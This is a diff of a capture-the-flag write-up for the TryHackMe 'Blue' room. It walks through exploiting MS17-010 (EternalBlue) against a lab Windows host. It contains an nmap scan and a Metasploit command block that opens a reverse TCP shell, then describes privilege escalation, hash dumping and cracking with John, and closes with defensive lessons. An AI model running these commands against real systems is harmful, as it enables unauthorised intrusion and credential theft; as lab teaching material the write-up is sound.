@@ -1,28 +1,59 @@
 # Blue
 
-## Room overview
+## Room summary
 
-A beginner Windows exploitation lab focused on service enumeration and the MS17-010 (EternalBlue) weakness. Use Nmap to identify exposed services, verify the vulnerable SMB service in the lab, and use Metasploit only against the assigned target. Record the evidence that supports each decision and distinguish initial access from post-exploitation checks.
+This completed Windows target demonstrates how an exposed, unpatched SMB service can lead to remote access through MS17-010 (EternalBlue), followed by privilege escalation, credential recovery, and host-file investigation. The room is a full exploit chain: recon → exploit selection → session handling → credential cracking → evidence collection.
 
-## Tools and concepts
+## Environment and tools
 
-Nmap, SMB enumeration utilities, Metasploit Framework, Windows shell
+- TryHackMe AttackBox or a VPN-connected Linux VM
+- Nmap for port and service discovery
+- Metasploit Framework for the lab exploit and session management
+- Meterpreter / Windows shell for post-exploitation checks
+- John the Ripper for the captured password hash
 
-## Workflow
+## Walkthrough
 
-1. Confirm the target IP and scan TCP ports; save the output and identify SMB (typically 445).
-2. Enumerate the SMB service and validate whether the exposed version/configuration matches the room's vulnerability clues.
-3. Select the relevant exploit module only after confirming the target and required options; review the module's options and check command before execution.
-4. Run the exploit against the room machine, verify the resulting session, then perform only the requested host-identification and flag-location tasks.
-5. Document the vulnerable condition, the access gained, and practical mitigations such as patching, disabling legacy SMB, and restricting network exposure.
+### 1. Enumerate the target
 
-## Notes to capture
+Start the target and use its assigned address throughout. Run a full TCP service scan, recording versions and scripts' relevant output:
 
-- Target or scenario and the scope of the exercise.
-- Commands, requests, or configuration changes used, with relevant output.
-- Evidence supporting each conclusion and any assumptions or limitations.
-- Security impact, practical remediation, and lessons to revisit.
+```bash
+nmap -sC -sV -p- -oN blue-nmap.txt MACHINE_IP
+```
 
-## Safety and scope
+The important lead is SMB on port 445. Check the service evidence for the MS17-010 vulnerability and use the room hints to confirm the target is the intended vulnerable host before attempting exploitation.
 
-Perform the practical steps only against the room-provided systems and data. Treat the notes as a record of the lab workflow, not as permission to test other targets.
+### 2. Gain a foothold with Metasploit
+
+Start `msfconsole`, search for the MS17-010 EternalBlue module, then inspect its information and required options. Set the target address and choose the reverse TCP shell payload used by the room:
+
+```text
+use exploit/windows/smb/ms17_010_eternalblue
+show options
+set RHOSTS MACHINE_IP
+set payload windows/x64/shell/reverse_tcp
+run
+```
+
+If the first attempt does not open a session, verify the target address and module options, background any existing shell, and retry as directed by the lab. Confirm that a shell is actually available before moving on.
+
+### 3. Escalate and manage the session
+
+Background the initial shell when Metasploit requires it, then use the room's escalation task to obtain an elevated Meterpreter session. Verify the session and privilege level rather than assuming exploit output means escalation succeeded. Keep track of session IDs when multiple sessions are open.
+
+### 4. Recover and crack the local password hash
+
+From the elevated session, use the room's hash-dumping step to collect local account hashes. Identify the non-default account, save its hash in a local file, and use John against the supplied wordlist. Review the recovered result with John's show function; retain only the evidence required by the room.
+
+### 5. Locate the three host markers
+
+Inspect the Windows system root, the location associated with stored Windows password material, and the Administrators' profile. Treat each marker as evidence of the stage reached, not as a conventional flag format.
+
+## Findings and defensive lessons
+
+The attack depended on an obsolete, vulnerable SMB implementation being reachable. Patch MS17-010, disable SMBv1 where possible, restrict SMB to trusted network segments, monitor unusual SMB exploit traffic, and use unique strong local credentials. Hash dumping is a post-exploitation consequence of excessive privilege; credential protections and least privilege limit the impact.
+
+## Evidence to retain
+
+Nmap output, module and option selection, proof of the established and elevated sessions, the hash-cracking result, and the locations of the three markers. Do not store recovered credentials in public notes.
